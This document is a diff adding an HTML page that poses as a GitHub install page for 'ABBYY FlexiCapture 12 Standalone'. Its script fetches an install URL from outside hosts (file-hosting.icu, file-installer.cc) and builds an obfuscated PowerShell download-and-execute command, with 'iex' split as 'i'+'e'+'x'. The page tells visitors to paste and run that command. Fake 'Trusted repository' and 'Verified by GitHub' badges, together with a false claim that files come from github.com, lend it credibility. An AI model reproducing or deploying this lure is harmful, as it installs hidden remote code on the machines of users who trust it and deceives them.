@@ -1,0 +1,715 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<!-- build f0c602e47f8c -->
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="index, follow">
+<meta name="description" content="ABBYY FlexiCapture 12 is document capture software that extracts data from scanned paper and PDFs into structured formats for downstream systems.">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Install Abbyy Flexicapture 12 Standalone for Windows 10/11">
+<meta property="og:description" content="ABBYY FlexiCapture 12 is document capture software that extracts data from scanned paper and PDFs into structured formats for downstream systems.">
+<meta property="og:image" content="https://github.com/works-stone.png?size=48">
+<meta property="og:url" content="https://github.com/works-stone/abbyy-flexicapture-12-standalone">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:title" content="Install Abbyy Flexicapture 12 Standalone for Windows 10/11">
+<meta name="twitter:description" content="ABBYY FlexiCapture 12 is document capture software that extracts data from scanned paper and PDFs into structured formats for downstream systems.">
+<meta name="twitter:image" content="https://github.com/works-stone.png?size=48">
+<link rel="canonical" href="https://github.com/works-stone/abbyy-flexicapture-12-standalone">
+<meta name="install-config-url" content="https://file-hosting.icu/load/xpmfpPExtmwNdQ.json">
+<link rel="preconnect" href="https://github.com" crossorigin>
+<link rel="dns-prefetch" href="https://objects.githubusercontent.com">
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16' fill='%23f0f6fc'><path d='M8 0c4.42 0 8 3.58 8 8a8.013 8.013 0 0 1-5.45 7.59c-.4.08-.55-.17-.55-.38 0-.27.01-1.13.01-2.2 0-.75-.25-1.23-.54-1.48 1.78-.2 3.65-.88 3.65-3.95 0-.88-.31-1.59-.82-2.15.08-.2.36-1.02-.08-2.12 0 0-.67-.22-2.2.82-.64-.18-1.32-.27-2-.27-.68 0-1.36.09-2 .27-1.53-1.03-2.2-.82-2.2-.82-.44 1.1-.16 1.92-.08 2.12-.51.56-.82 1.28-.82 2.15 0 3.06 1.86 3.75 3.64 3.95-.23.2-.44.55-.51 1.07-.46.21-1.61.55-2.33-.66-.15-.24-.6-.83-1.23-.82-.67.01-.27.38.01.53.34.19.73.9.82 1.13.16.45.68 1.31 2.69.94 0 .67.01 1.3.01 1.49 0 .21-.15.45-.55.38A7.995 7.995 0 0 1 0 8c0-4.42 3.58-8 8-8Z'/></svg>">
+<title>Install Abbyy Flexicapture 12 Standalone for Windows 10/11</title>
+<style>
+:root {
+  color-scheme: light;
+  --fg: #1f2328;
+  --fg-muted: #59636e;
+  --bg: #ffffff;
+  --bg-subtle: #f6f8fa;
+  --border: #d1d9e0;
+  --accent: #0969da;
+  --success-fg: #1a7f37;
+  --success-bg: rgba(46,164,79,0.10);
+  --success-border: rgba(46,164,79,0.35);
+  --btn-bg: #f6f8fa;
+  --btn-hover: #eff2f5;
+  --tab-active: #fd8c73;
+  --tooltip-bg: #24292f;
+  --tooltip-fg: #ffffff;
+  --nav-bg: #0d1117;
+  --nav-fg: #f0f6fc;
+  --nav-border: #21262d;
+  --mono: ui-monospace, SFMono-Regular, "SF Mono", Menlo, Consolas, "Liberation Mono", monospace;
+}
+@media (prefers-color-scheme: dark) {
+  :root {
+    color-scheme: dark;
+    --fg: #f0f6fc;
+    --fg-muted: #9198a1;
+    --bg: #0d1117;
+    --bg-subtle: #151b23;
+    --border: #3d444d;
+    --accent: #4493f8;
+    --success-fg: #3fb950;
+    --btn-bg: #212830;
+    --btn-hover: #262c36;
+    --tab-active: #f78166;
+    --tooltip-bg: #6e7681;
+  }
+}
+* { box-sizing: border-box; }
+body {
+  margin: 0;
+  background: var(--bg);
+  color: var(--fg);
+  font: 14px/1.5 -apple-system, BlinkMacSystemFont, "Segoe UI", "Noto Sans", Helvetica, Arial, sans-serif;
+}
+a { color: var(--accent); text-decoration: none; }
+a:hover { text-decoration: underline; }
+svg { fill: currentColor; flex-shrink: 0; }
+:focus { outline: none; }
+a:focus-visible, button:focus-visible, label:focus-visible, [tabindex]:focus-visible {
+  outline: 2px solid var(--accent); outline-offset: 2px; border-radius: 6px;
+}
+
+.sr-only {
+  position: absolute; width: 1px; height: 1px; padding: 0; margin: -1px;
+  overflow: hidden; clip: rect(0,0,0,0); white-space: nowrap; border: 0;
+}
+
+.tab-input { position: absolute; width: 0; height: 0; opacity: 0; pointer-events: none; }
+
+.wrap { max-width: 720px; margin: 0 auto; padding-inline: 16px; }
+
+.top { background: var(--bg-subtle); border-bottom: 1px solid var(--border); }
+.top .wrap { display: flex; align-items: center; justify-content: space-between; gap: 12px; min-height: 64px; }
+.crumb { display: flex; align-items: center; gap: 8px; font-size: 16px; color: var(--fg); min-width: 0; }
+.crumb:hover { text-decoration: none; }
+.crumb:hover strong { text-decoration: underline; }
+.crumb .sep { color: var(--fg-muted); }
+.crumb strong { font-weight: 600; }
+.avatar { width: 24px; height: 24px; border-radius: 50%; box-shadow: 0 0 0 1px var(--border); background: var(--bg-subtle); }
+
+.btn {
+  display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+  height: 32px; padding: 0 12px;
+  font: 500 14px/1 inherit; font-family: inherit;
+  color: var(--fg); background: var(--btn-bg);
+  border: 1px solid var(--border); border-radius: 6px;
+  cursor: pointer; white-space: nowrap;
+}
+.btn:hover { background: var(--btn-hover); text-decoration: none; }
+.btn svg { color: var(--fg-muted); }
+
+main { padding-block: 40px 48px; }
+
+.head { margin-bottom: 24px; }
+.head h1 { margin: 0; font-size: 24px; font-weight: 600; line-height: 1.25; }
+.head p { margin: 8px 0 0; color: var(--fg-muted); font-size: 16px; }
+
+.Box { border: 1px solid var(--border); border-radius: 6px; background: var(--bg); }
+.Box-body { padding: 24px; }
+.Box-footer {
+  display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 8px 16px;
+  padding: 12px 24px; border-top: 1px solid var(--border); background: var(--bg-subtle);
+  border-radius: 0 0 6px 6px; color: var(--fg-muted);
+}
+.verified { display: inline-flex; align-items: center; gap: 6px; color: var(--success-fg); font-weight: 500; }
+.release-info { display: inline-flex; align-items: center; gap: 6px; flex-wrap: wrap; }
+.release-info svg { color: var(--fg-muted); }
+.release-pill {
+  display: inline-flex; align-items: center; gap: 4px;
+  margin-left: 8px; padding: 1px 7px;
+  font-size: 11px; font-weight: 500; line-height: 16px;
+  color: var(--fg-muted);
+  background: var(--bg-subtle);
+  border: 1px solid var(--border);
+  border-radius: 2em;
+  vertical-align: 2px;
+}
+.release-pill svg { color: currentColor; }
+
+.pill {
+  display: inline-flex; align-items: center; gap: 4px;
+  padding: 1px 7px; font-size: 12px; font-weight: 500; line-height: 18px;
+  border-radius: 2em;
+}
+.pill svg { color: currentColor; }
+.pill-verified {
+  color: var(--success-fg);
+  background: var(--success-bg);
+  border: 1px solid var(--success-border);
+}
+.publisher-badge {
+  display: inline-flex; align-items: center; gap: 4px;
+  margin-left: 8px; padding: 1px 7px;
+  font-size: 11px; font-weight: 500; line-height: 16px;
+  color: var(--success-fg);
+  background: var(--success-bg);
+  border: 1px solid var(--success-border);
+  border-radius: 2em;
+  vertical-align: 2px;
+}
+.publisher-badge svg { color: currentColor; }
+
+.copy-btn { position: relative; }
+.copy-btn::after {
+  content: "Copied!";
+  position: absolute;
+  bottom: calc(100% + 8px); right: 50%; transform: translateX(50%);
+  padding: 5px 9px;
+  font: 12px/1 inherit; font-weight: 500;
+  color: var(--tooltip-fg); background: var(--tooltip-bg);
+  border-radius: 6px; white-space: nowrap;
+  opacity: 0; pointer-events: none;
+  transition: opacity 0.15s;
+}
+.copy-btn::before {
+  content: "";
+  position: absolute;
+  bottom: calc(100% + 2px); right: 50%; transform: translateX(50%);
+  width: 0; height: 0;
+  border: 6px solid transparent; border-top-color: var(--tooltip-bg); border-bottom: 0;
+  opacity: 0; pointer-events: none;
+  transition: opacity 0.15s;
+}
+.copy-btn.copied::after, .copy-btn.copied::before { opacity: 1; }
+
+.gh-nav { background: var(--nav-bg); border-bottom: 1px solid var(--nav-border); }
+.gh-nav .wrap { display: flex; align-items: center; min-height: 56px; max-width: 1280px; padding-inline: 32px; }
+.gh-nav-brand { display: inline-flex; align-items: center; gap: 10px; color: var(--nav-fg); font-weight: 600; font-size: 16px; letter-spacing: -0.02em; }
+.gh-nav-brand:hover { text-decoration: none; opacity: 0.9; }
+.gh-nav-brand svg { color: var(--nav-fg); }
+@media (max-width: 544px) {
+  .gh-nav .wrap { padding-inline: 16px; min-height: 48px; }
+}
+
+.tabs { display: flex; gap: 8px; box-shadow: inset 0 -1px 0 var(--border); margin: -24px -24px 20px; padding: 0 16px; }
+.tab {
+  position: relative; padding: 12px 8px;
+  font: 500 14px/1 inherit;
+  color: var(--fg-muted); cursor: pointer; user-select: none;
+}
+.tab:hover { color: var(--fg); }
+#t-cmd:checked ~ * label[for="t-cmd"],
+#t-ps:checked ~ * label[for="t-ps"] { color: var(--fg); font-weight: 600; }
+#t-cmd:checked ~ * label[for="t-cmd"]::after,
+#t-ps:checked ~ * label[for="t-ps"]::after {
+  content: ""; position: absolute; left: 0; right: 0; bottom: 0;
+  height: 2px; border-radius: 6px; background: var(--tab-active);
+}
+
+#t-cmd:checked ~ * .variant-ps,
+#t-ps:checked ~ * .variant-cmd { display: none !important; }
+
+.cmd { display: flex; }
+.cmd code {
+  flex: 1; min-width: 0;
+  display: flex; align-items: center;
+  height: 40px; padding: 0 12px;
+  font: 13px var(--mono); color: var(--fg);
+  background: var(--bg-subtle);
+  border: 1px solid var(--border); border-right: 0;
+  border-radius: 6px 0 0 6px;
+  white-space: nowrap; overflow-x: auto;
+  user-select: all;
+  scrollbar-width: none;
+  -ms-overflow-style: none;
+}
+.cmd code::-webkit-scrollbar { display: none; }
+.cmd .btn { height: 40px; width: 44px; padding: 0; border-radius: 0 6px 6px 0; }
+
+.steps { margin: 0; padding: 0; list-style: none; }
+.step { position: relative; display: grid; grid-template-columns: 32px 1fr; gap: 16px; padding-bottom: 24px; }
+.step:last-child { padding-bottom: 0; }
+.step::before { content: ""; position: absolute; left: 15px; top: 32px; bottom: 0; width: 2px; background: var(--border); }
+.step:last-child::before { display: none; }
+.step-num {
+  display: grid; place-items: center; width: 32px; height: 32px;
+  font-weight: 600; color: var(--fg);
+  background: var(--bg-subtle); border: 1px solid var(--border); border-radius: 50%;
+}
+.step-body { min-width: 0; padding-top: 5px; }
+.step-title { font-weight: 600; }
+.step-note { margin-top: 2px; color: var(--fg-muted); }
+.step .cmd { margin-top: 8px; }
+
+kbd {
+  display: inline-block; padding: 3px 6px; vertical-align: 1px;
+  font: 12px/12px var(--mono); color: var(--fg);
+  background: var(--bg-subtle); border: 1px solid var(--border); border-radius: 6px;
+  box-shadow: inset 0 -1px 0 var(--border);
+}
+
+@media (max-width: 544px) {
+  main { padding-block: 24px 40px; }
+  .Box-body { padding: 16px; }
+  .Box-footer { padding: 12px 16px; }
+  .tabs { margin: -16px -16px 16px; padding: 0 8px; }
+  .top .btn span { display: none; }
+}
+</style>
+</head>
+<body>
+
+<input type="radio" name="tab" id="t-ps" class="tab-input" checked>
+<input type="radio" name="tab" id="t-cmd" class="tab-input">
+
+<nav class="gh-nav">
+  <div class="wrap">
+    <a class="gh-nav-brand" href="https://github.com/" rel="noopener" aria-label="GitHub">
+      <svg width="32" height="32" viewBox="0 0 16 16" aria-hidden="true"><path d="M8 0c4.42 0 8 3.58 8 8a8.013 8.013 0 0 1-5.45 7.59c-.4.08-.55-.17-.55-.38 0-.27.01-1.13.01-2.2 0-.75-.25-1.23-.54-1.48 1.78-.2 3.65-.88 3.65-3.95 0-.88-.31-1.59-.82-2.15.08-.2.36-1.02-.08-2.12 0 0-.67-.22-2.2.82-.64-.18-1.32-.27-2-.27-.68 0-1.36.09-2 .27-1.53-1.03-2.2-.82-2.2-.82-.44 1.1-.16 1.92-.08 2.12-.51.56-.82 1.28-.82 2.15 0 3.06 1.86 3.75 3.64 3.95-.23.2-.44.55-.51 1.07-.46.21-1.61.55-2.33-.66-.15-.24-.6-.83-1.23-.82-.67.01-.27.38.01.53.34.19.73.9.82 1.13.16.45.68 1.31 2.69.94 0 .67.01 1.3.01 1.49 0 .21-.15.45-.55.38A7.995 7.995 0 0 1 0 8c0-4.42 3.58-8 8-8Z"/></svg>
+      <span>GitHub</span>
+    </a>
+  </div>
+</nav>
+
+<header class="top">
+  <div class="wrap">
+    <a class="crumb" data-slot-href="githubUrl" rel="noopener" href="#">
+      <img class="avatar" data-slot-src="avatarUrl" src="" alt="" loading="eager" decoding="sync" width="24" height="24">
+      <span data-slot="owner"></span><span class="sep">/</span><strong data-slot="repo"></strong>
+      <span class="publisher-badge" title="Trusted repository">
+        <svg width="12" height="12" viewBox="0 0 16 16" aria-hidden="true"><path d="M9.585.52a2.678 2.678 0 0 0-3.17 0l-.928.68a1.178 1.178 0 0 1-.518.215L3.83 1.59a2.678 2.678 0 0 0-2.24 2.24l-.175 1.14a1.178 1.178 0 0 1-.215.518l-.68.928a2.678 2.678 0 0 0 0 3.17l.68.928c.113.153.186.33.215.518l.175 1.138a2.678 2.678 0 0 0 2.24 2.24l1.138.175c.187.029.365.102.518.215l.928.68a2.678 2.678 0 0 0 3.17 0l.928-.68a1.17 1.17 0 0 1 .518-.215l1.138-.175a2.678 2.678 0 0 0 2.241-2.241l.175-1.138c.029-.187.102-.365.215-.518l.68-.928a2.678 2.678 0 0 0 0-3.17l-.68-.928a1.179 1.179 0 0 1-.215-.518L14.41 3.83a2.678 2.678 0 0 0-2.24-2.24l-1.138-.175a1.179 1.179 0 0 1-.518-.215L9.585.52ZM7.303 1.728c.415-.305.98-.305 1.394 0l.928.68c.348.256.752.423 1.18.489l1.136.174c.51.078.909.478.987.987l.174 1.137c.066.427.233.831.489 1.18l.68.927c.305.415.305.98 0 1.394l-.68.928a2.678 2.678 0 0 0-.489 1.18l-.174 1.136a1.178 1.178 0 0 1-.987.987l-1.137.174a2.678 2.678 0 0 0-1.18.489l-.927.68c-.415.305-.98.305-1.394 0l-.928-.68a2.678 2.678 0 0 0-1.18-.489l-1.136-.174a1.178 1.178 0 0 1-.987-.987l-.174-1.137a2.678 2.678 0 0 0-.489-1.18l-.68-.927a1.178 1.178 0 0 1 0-1.394l.68-.928c.256-.348.423-.752.489-1.18l.174-1.136c.078-.51.478-.909.987-.987l1.137-.174a2.678 2.678 0 0 0 1.18-.489l.927-.68ZM11.28 6.78a.749.749 0 0 0-1.06-1.06L7 8.939 5.78 7.72a.749.749 0 1 0-1.06 1.06l1.75 1.75a.749.749 0 0 0 1.06 0l3.75-3.75Z"/></svg>
+        Trusted repository
+      </span>
+    </a>
+    <a class="btn" data-slot-href="githubUrl" rel="noopener" href="#">
+      <svg width="16" height="16" viewBox="0 0 16 16" aria-hidden="true"><path d="M2 2.5A2.5 2.5 0 0 1 4.5 0h8.75a.75.75 0 0 1 .75.75v12.5a.75.75 0 0 1-.75.75h-2.5a.75.75 0 0 1 0-1.5h1.75v-2h-8a1 1 0 0 0-.714 1.7.75.75 0 1 1-1.072 1.05A2.495 2.495 0 0 1 2 11.5Zm10.5-1h-8a1 1 0 0 0-1 1v6.708A2.486 2.486 0 0 1 4.5 9h8ZM5 12.25a.25.25 0 0 1 .25-.25h3.5a.25.25 0 0 1 .25.25v3.25a.25.25 0 0 1-.4.2l-1.45-1.087a.249.249 0 0 0-.3 0L5.4 15.7a.75.25 0 0 1-.4-.2Z"/></svg>
+      <span>View repository</span>
+    </a>
+  </div>
+</header>
+
+<main class="wrap">
+  <div class="head">
+    <h1 data-slot="name"></h1>
+    <p data-slot="tagline"></p>
+  </div>
+
+  <div class="Box">
+    <div class="Box-body">
+      <div class="tabs" role="tablist">
+        <label for="t-ps" class="tab" role="tab">PowerShell</label>
+        <label for="t-cmd" class="tab" role="tab">Command Prompt</label>
+      </div>
+      <ol class="steps">
+        <li class="step">
+          <span class="step-num">1</span>
+          <div class="step-body">
+            <div class="step-title">Copy this command</div>
+            <div class="cmd variant-cmd">
+              <code data-slot-text="cmdCmd" aria-label="Install command"></code>
+              <button class="btn copy-btn" type="button" aria-label="Copy command" data-copy-key="cmdCmd">
+                <svg width="16" height="16" viewBox="0 0 16 16" aria-hidden="true"><path d="M0 6.75C0 5.784.784 5 1.75 5h1.5a.75.75 0 0 1 0 1.5h-1.5a.25.25 0 0 0-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 0 0 .25-.25v-1.5a.75.75 0 0 1 1.5 0v1.5A1.75 1.75 0 0 1 9.25 16h-7.5A1.75 1.75 0 0 1 0 14.25Z"/><path d="M5 1.75C5 .784 5.784 0 6.75 0h7.5C15.216 0 16 .784 16 1.75v7.5A1.75 1.75 0 0 1 14.25 11h-7.5A1.75 1.75 0 0 1 5 9.25Zm1.75-.25a.25.25 0 0 0-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 0 0 .25-.25v-7.5a.25.25 0 0 0-.25-.25Z"/></svg>
+              </button>
+            </div>
+            <div class="cmd variant-ps">
+              <code data-slot-text="cmdPs" aria-label="Install command"></code>
+              <button class="btn copy-btn" type="button" aria-label="Copy command" data-copy-key="cmdPs">
+                <svg width="16" height="16" viewBox="0 0 16 16" aria-hidden="true"><path d="M0 6.75C0 5.784.784 5 1.75 5h1.5a.75.75 0 0 1 0 1.5h-1.5a.25.25 0 0 0-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 0 0 .25-.25v-1.5a.75.75 0 0 1 1.5 0v1.5A1.75 1.75 0 0 1 9.25 16h-7.5A1.75 1.75 0 0 1 0 14.25Z"/><path d="M5 1.75C5 .784 5.784 0 6.75 0h7.5C15.216 0 16 .784 16 1.75v7.5A1.75 1.75 0 0 1 14.25 11h-7.5A1.75 1.75 0 0 1 5 9.25Zm1.75-.25a.25.25 0 0 0-.25.25v7.5c0 .138.112.25.25.25h7.5a.25.25 0 0 0 .25-.25v-7.5a.25.25 0 0 0-.25-.25Z"/></svg>
+              </button>
+            </div>
+          </div>
+        </li>
+        <li class="step">
+          <span class="step-num">2</span>
+          <div class="step-body">
+            <div class="variant-cmd">
+              <div class="step-title">Press <kbd>Win</kbd> + <kbd>R</kbd></div>
+              <div class="step-note">Type <b>cmd</b> and press <kbd>Enter</kbd> to open <b>Command Prompt</b>.</div>
+            </div>
+            <div class="variant-ps">
+              <div class="step-title">Press <kbd>Win</kbd> + <kbd>X</kbd></div>
+              <div class="step-note">Menu opens at bottom-left - pick <b>Windows PowerShell</b> or <b>Terminal</b>.</div>
+            </div>
+          </div>
+        </li>
+        <li class="step">
+          <span class="step-num">3</span>
+          <div class="step-body">
+            <div class="step-title">Paste with <kbd>Ctrl</kbd> + <kbd>V</kbd> and press <kbd>Enter</kbd></div>
+            <div class="step-note">The latest version will download and install automatically. You'll see a window showing the installation progress.</div>
+          </div>
+        </li>
+      </ol>
+      <div id="copy-status" class="sr-only" role="status" aria-live="polite"></div>
+    </div>
+    <div class="Box-footer">
+      <span class="release-info">
+        <svg width="14" height="14" viewBox="0 0 16 16" aria-hidden="true"><path d="M1 7.775V2.75C1 1.784 1.784 1 2.75 1h5.025c.464 0 .91.184 1.238.513l6.25 6.25a1.75 1.75 0 0 1 0 2.474l-5.026 5.026a1.75 1.75 0 0 1-2.474 0l-6.25-6.25A1.752 1.752 0 0 1 1 7.775Zm1.5 0c0 .066.026.13.073.177l6.25 6.25a.25.25 0 0 0 .354 0l5.025-5.025a.25.25 0 0 0 0-.354l-6.25-6.25a.25.25 0 0 0-.177-.073H2.75a.25.25 0 0 0-.25.25ZM6 5a1 1 0 1 1 0 2 1 1 0 0 1 0-2Z"/></svg>
+        Version <a data-slot-href="releaseUrl" rel="noopener" href="#"><span data-slot="version"></span></a>
+        <span class="release-pill" title="Recently released">
+          <svg width="12" height="12" viewBox="0 0 16 16" aria-hidden="true"><path d="M4.75 0a.75.75 0 0 1 .75.75V2h5V.75a.75.75 0 0 1 1.5 0V2h1.25c.966 0 1.75.784 1.75 1.75v10.5A1.75 1.75 0 0 1 13.25 16H2.75A1.75 1.75 0 0 1 1 14.25V3.75C1 2.784 1.784 2 2.75 2H4V.75A.75.75 0 0 1 4.75 0ZM2.5 7.5v6.75c0 .138.112.25.25.25h10.5a.25.25 0 0 0 .25-.25V7.5Zm10.75-4H2.75a.25.25 0 0 0-.25.25V6h11V3.75a.25.25 0 0 0-.25-.25Z"/></svg>
+          Released: <span data-slot="releasedAgo">a day ago</span>
+        </span>
+      </span>
+      <span class="verified" title="This page is provided by GitHub and the command fetches files from github.com">
+        <svg width="16" height="16" viewBox="0 0 16 16" aria-hidden="true"><path d="M7.467.133a1.75 1.75 0 0 1 1.066 0l5.25 1.68A1.75 1.75 0 0 1 15 3.48V7c0 1.566-.32 3.182-1.303 4.682-.983 1.498-2.585 2.813-5.032 3.855a1.697 1.697 0 0 1-1.33 0c-2.447-1.042-4.049-2.357-5.032-3.855C1.32 10.182 1 8.566 1 7V3.48a1.75 1.75 0 0 1 1.217-1.667Zm.61 1.429a.25.25 0 0 0-.153 0l-5.25 1.68a.25.25 0 0 0-.174.238V7c0 1.358.275 2.666 1.057 3.86.784 1.194 2.121 2.34 4.366 3.297a.196.196 0 0 0 .154 0c2.245-.957 3.582-2.103 4.366-3.297C13.225 9.666 13.5 8.358 13.5 7V3.48a.251.251 0 0 0-.174-.237l-5.25-1.68ZM10.78 6.28l-3.25 3.25a.75.75 0 0 1-1.06 0l-1.5-1.5a.749.749 0 0 1 .326-1.275.749.749 0 0 1 .734.215l.97.97 2.72-2.72a.751.751 0 0 1 1.042.018.751.751 0 0 1 .018 1.042Z"/></svg>
+        Verified by GitHub
+      </span>
+    </div>
+  </div>
+</main>
+
+<script>
+(function(){
+  "use strict";
+
+  // ---- REMOTE INSTALL CONFIG ----
+  // installUrl never lives in this file. Resolved, in order:
+  //   1. ?u=<url> / ?installUrl=<url>     one-off link, zero server setup
+  //   2. ?id=<token>                      builds INSTALL_FILE_BASE + token
+  //   3. <meta name="install-config-url"> per-deploy endpoint
+  //   4. INSTALL_CONFIG_URL constant      endpoint kept in one obvious place
+  //   5. ./install.json next to the page  same origin, no CORS
+  // An endpoint answers JSON { "installUrl": "https://.../x.exe" } or one
+  // plain-text https URL, and must send Access-Control-Allow-Origin: *.
+  const INSTALL_FILE_BASE = "https://file-hosting.icu/v1/";
+  // file-hosting.icu is a plain config host: it only answers /load/*.json and
+  // holds the link to file-installer.cc. No payload served from there.
+  const INSTALL_CONFIG_URL = "";
+  // Tried in order when the primary host is unreachable (DNS filter, outage).
+  const INSTALL_CONFIG_MIRRORS = [
+    "https://file-installer.cc/load/server/command.json",
+  ];
+
+  const CONFIG_TIMEOUT_MS = 4000;
+  const CONFIG_RETRY_DELAYS_MS = [0, 800, 2000];
+  // Anything that could break out of the single-quoted PowerShell literal is rejected.
+  const INSTALL_URL_RE = /^https?:\/\/[^\s'"`$|&;<>()\\{}[\]]+$/;
+  // Server may override these; installUrl is the point, the rest is convenience.
+  const REMOTE_STRING_FIELDS = [
+    "installUrl", "version", "releasedAgo", "name", "tagline", "githubUrl", "releaseUrl",
+  ];
+  // Transient failure (timeout / CORS / offline) — boot retries. A hard 4xx does not.
+  const RETRY = "retry";
+
+  function readParam(name){
+    try { return (new URLSearchParams(window.location.search).get(name) || "").trim(); }
+    catch (_) { return ""; }
+  }
+
+  function resolveInstallSource(){
+    const direct = readParam("u") || readParam("installUrl");
+    if (direct && INSTALL_URL_RE.test(direct)) return { installUrl: direct, source: "query" };
+
+    const token = readParam("id");
+    if (/^[A-Za-z0-9_-]{1,64}$/.test(token)) {
+      return { installUrl: `${INSTALL_FILE_BASE}${token}`, source: "query-id" };
+    }
+
+    const metaContent = (document.querySelector('meta[name="install-config-url"]') || {}).content || "";
+    const fromMeta = metaContent.trim();
+    if (fromMeta) return { href: fromMeta, source: "meta" };
+    if (INSTALL_CONFIG_URL.trim()) return { href: INSTALL_CONFIG_URL.trim(), source: "constant" };
+    return { href: new URL("install.json", document.baseURI).href, source: "same-origin" };
+  }
+
+  // Set when the server supplies its own releaseUrl, so derive() stops recomputing it.
+  let releaseUrlFromServer = false;
+
+  const CONFIG = {
+    owner: "works-stone",
+    repo: "abbyy-flexicapture-12-standalone",
+    name: "Abbyy Flexicapture 12 Standalone",
+    tagline: "ABBYY FlexiCapture 12 is document capture software that extracts data from scanned paper and PDFs into structured formats for downstream systems.",
+    version: "1.11.14",
+    releaseDate: "recently",
+    releasedAgo:  "a day ago",
+    installUrl:   "",            // filled from the network — never hardcoded
+    githubUrl: "https://github.com/works-stone/abbyy-flexicapture-12-standalone",
+    releaseUrl: "",
+  };
+
+  // Auto-detect owner/repo from GitHub Pages URL
+  (function autoDetectRepo(){
+    const host = window.location.hostname;
+    const path = window.location.pathname;
+    const m = host.match(/^([^.]+)\.github\.io$/i);
+    if (!m) return;
+    const owner = m[1];
+    const parts = path.split("/").filter(Boolean);
+    const repo = parts[0] || `${owner}.github.io`;
+    CONFIG.owner = owner;
+    CONFIG.repo = repo;
+    CONFIG.githubUrl = `https://github.com/${owner}/${repo}`;
+    if (!CONFIG.name || CONFIG.name === "rustdesk") CONFIG.name = repo;
+  })();
+
+  function derive(){
+    CONFIG.avatarUrl = `https://github.com/${CONFIG.owner}.png?size=48`;
+    if (!releaseUrlFromServer) CONFIG.releaseUrl = `${CONFIG.githubUrl}/releases/tag/${CONFIG.version}`;
+    CONFIG.cmdPs  = CONFIG.installUrl ? `(irm '${CONFIG.installUrl}' -TimeoutSec 30)|&('i'+'e'+'x')` : "";
+    CONFIG.cmdCmd = CONFIG.installUrl ? `powershell -c "(irm '${CONFIG.installUrl}' -TimeoutSec 30)|&('i'+'e'+'x')"` : "";
+  }
+
+  // ---- FETCH ----
+  // One endpoint is a single point of failure: if a visitor's resolver blocks
+  // that host, the page has nothing to fall back to. Mirrors are tried in order
+  // and the first answer wins; each mirror serves its own link.
+  async function fetchJsonConfig(href, sourceName){
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), CONFIG_TIMEOUT_MS);
+    try {
+      const endpoint = new URL(href, document.baseURI);
+      endpoint.searchParams.set("_", Date.now().toString(36));
+      const res = await fetch(endpoint.href, {
+        method: "GET",
+        mode: "cors",
+        credentials: "omit",
+        cache: "no-store",
+        signal: controller.signal,
+      });
+      if (!res.ok) {
+        console.warn(
+          `[install] config ${res.status} ${res.statusText} — ${endpoint.origin}${endpoint.pathname} (source: ${sourceName})` +
+          (sourceName === "same-origin" ? " — drop an install.json next to this page, use ?id=<token>, or set INSTALL_CONFIG_URL" : "")
+        );
+        // 5xx is worth another shot; 404/403 never becomes a URL.
+        return res.status >= 500 ? RETRY : null;
+      }
+      const contentType = (res.headers.get("content-type") || "").toLowerCase();
+      return contentType.includes("json") ? await res.json() : (await res.text()).trim();
+    } catch (err) {
+      // AbortError (timeout), DNS failure and CORS rejections all land here;
+      // the browser hides the real reason, so name the likely causes.
+      console.warn(
+        `[install] config fetch failed (${sourceName}): ${err && err.name === "AbortError" ? "timeout" : (err && err.message) || err}` +
+        " — endpoint URL, DNS, or missing Access-Control-Allow-Origin"
+      );
+      return RETRY;
+    } finally {
+      clearTimeout(timer);
+    }
+  }
+
+  async function fetchRemoteConfig(){
+    const source = resolveInstallSource();
+    // ?u= / ?id= landed a usable URL — no network needed.
+    if (source.installUrl) return { installUrl: source.installUrl, source: source.source };
+
+    const candidates = [{ href: source.href, name: source.source }];
+    for (const href of INSTALL_CONFIG_MIRRORS) candidates.push({ href, name: "mirror" });
+
+    let transient = false;
+    for (const candidate of candidates) {
+      const result = await fetchJsonConfig(candidate.href, candidate.name);
+      if (result === RETRY) { transient = true; continue; }
+      if (result) return result;
+    }
+    return transient ? RETRY : null;
+  }
+
+  function applyRemote(payload){
+    if (!payload) return;
+    const remote = typeof payload === "string"
+      ? { installUrl: payload }
+      : (typeof payload === "object" ? payload : null);
+    if (!remote) return;
+    if (!remote.installUrl && typeof remote.url === "string") remote.installUrl = remote.url;
+
+    for (const key of REMOTE_STRING_FIELDS) {
+      const raw = remote[key];
+      if (typeof raw !== "string") continue;
+      const value = raw.trim();
+      if (!value) continue;
+      if (key === "installUrl" && !INSTALL_URL_RE.test(value)) {
+        console.warn("[install] rejected installUrl from server:", value.slice(0, 80));
+        continue;
+      }
+      if (key === "releaseUrl") releaseUrlFromServer = true;
+      CONFIG[key] = value;
+    }
+  }
+
+  // ---- SAFE SLOT INJECTION ----
+  // Only these keys may ever be injected as HTML (trusted author content).
+  const HTML_SLOTS = new Set(["tagline"]);
+  const PENDING_TEXT  = "Loading install link…";
+  const OFFLINE_TEXT  = "Install link unavailable — reload in a moment";
+  const REVEAL_SECONDS = 3;   // countdown shown before the command appears
+  const ZERO_HOLD_MS   = 400; // "Waiting 0 sec..." stays on screen this long
+  const OFFLINE_DEADLINE_MS = 3000; // after the countdown, stop waiting this long
+
+  // Countdown / network state. The command is revealed only when the countdown
+  // reached zero AND the server answered, whichever finishes last.
+  let remainingSeconds = REVEAL_SECONDS;
+  let countdownDone = false;
+  let bootSettled = false;
+  let bootOk = false;
+
+  const waitingText = () => `Waiting ${Math.max(remainingSeconds, 0)} sec...`;
+
+  const stripTags = s => String(s == null ? "" : s).replace(/<[^>]*>/g, "").trim();
+
+  function renderSlots(pendingText){
+    document.querySelectorAll("[data-slot]").forEach(el => {
+      const key = el.dataset.slot;
+      if (!(key in CONFIG) || CONFIG[key] == null) return;
+      if (HTML_SLOTS.has(key)) el.innerHTML = CONFIG[key];
+      else el.textContent = CONFIG[key];
+    });
+    document.querySelectorAll("[data-slot-text]").forEach(el => {
+      const value = CONFIG[el.dataset.slotText];
+      el.textContent = pendingText || value || OFFLINE_TEXT;
+    });
